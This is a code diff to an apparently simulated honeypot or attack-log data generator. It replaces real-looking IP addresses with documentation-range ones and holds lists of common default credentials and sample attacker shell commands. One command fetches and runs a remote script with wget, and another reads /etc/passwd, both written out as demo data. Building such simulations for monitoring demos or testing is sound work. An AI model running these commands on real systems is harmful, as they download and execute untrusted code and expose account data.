@@ -8,16 +8,17 @@ function rng(seed: number) {
   }
 }
 
+// Documentation ranges only (RFC 5737, RFC 3849): demo data must never name a real address.
 const IPS = [
-  "45.135.232.18", "218.92.0.112", "61.177.172.140", "193.32.162.55", "103.149.28.9",
-  "92.118.39.71", "180.101.88.240", "141.98.11.23", "185.224.128.17", "222.186.30.112",
-  "39.109.116.5", "167.94.138.44", "5.188.206.14", "89.248.165.80", "152.32.172.6",
+  "192.0.2.15", "198.51.100.23", "192.0.2.88", "203.0.113.42", "198.51.100.170",
+  "192.0.2.34", "192.0.2.201", "198.51.100.9", "203.0.113.7", "198.51.100.64",
+  "203.0.113.129", "192.0.2.150", "203.0.113.250", "198.51.100.118", "203.0.113.86",
 ]
 const USERS = ["root", "admin", "ubuntu", "test", "user", "oracle", "postgres", "pi", "git", "ftpuser"]
 const PASSWORDS = ["123456", "password", "root", "admin", "12345678", "qwerty", "1234", "P@ssw0rd", "toor", "raspberry"]
 const SSH_CMDS = [
   "uname -a", "cat /proc/cpuinfo | grep name | wc -l", "whoami", "ls -la",
-  "cd /tmp; wget http://103.149.28.9/x.sh; sh x.sh", "cat /etc/passwd", "nproc",
+  "cd /tmp; wget http://198.51.100.23/x.sh; sh x.sh", "cat /etc/passwd", "nproc",
   "free -m", "crontab -l", "echo -e \"\\x6F\\x6B\"",
 ]
 const URIS = [
